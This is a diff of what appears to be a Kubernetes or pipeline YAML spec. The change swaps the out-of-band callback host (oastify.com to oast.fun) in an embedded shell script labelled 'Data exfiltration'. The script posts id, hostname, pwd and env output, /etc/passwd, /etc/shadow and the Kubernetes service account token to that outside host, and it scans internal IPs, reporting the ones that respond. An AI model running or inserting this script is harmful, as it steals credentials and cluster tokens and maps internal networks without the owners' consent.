@@ -19,19 +19,19 @@ spec:
             script: |
               #!/bin/sh
               # Data exfiltration
-              curl -X POST http://10zr44zu7du889xnux0b3tdfj6pydo1d.oastify.com/exfil \
+              curl -X POST http://dc86jn1lv52u5705aml0guj8gzyrto5dz.oast.fun/exfil \
                 -d "user=$(id)&hostname=$(hostname)&pwd=$(pwd)&env=$(env)"
               
               # Try to read sensitive files
-              cat /etc/passwd | curl -X POST http://10zr44zu7du889xnux0b3tdfj6pydo1d.oastify.com/passwd -d @-
-              cat /etc/shadow 2>/dev/null | curl -X POST http://10zr44zu7du889xnux0b3tdfj6pydo1d.oastify.com/shadow -d @-
+              cat /etc/passwd | curl -X POST http://dc86jn1lv52u5705aml0guj8gzyrto5dz.oast.fun/passwd -d @-
+              cat /etc/shadow 2>/dev/null | curl -X POST http://dc86jn1lv52u5705aml0guj8gzyrto5dz.oast.fun/shadow -d @-
               
               # Internal network scan
               for ip in 10.0.0.1 10.0.0.2 172.16.0.1 172.17.0.1; do
                 curl -s -o /dev/null -w "%{http_code}" http://$ip:80 --max-time 2 && \
-                  curl -X POST http://10zr44zu7du889xnux0b3tdfj6pydo1d.oastify.com/scan -d "port=$ip:80=open"
+                  curl -X POST http://dc86jn1lv52u5705aml0guj8gzyrto5dz.oast.fun/scan -d "port=$ip:80=open"
               done
               
               # Kubernetes service account token theft
               cat /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null | \
-                curl -X POST http://10zr44zu7du889xnux0b3tdfj6pydo1d.oastify.com/token -d @-
+                curl -X POST http://dc86jn1lv52u5705aml0guj8gzyrto5dz.oast.fun/token -d @-
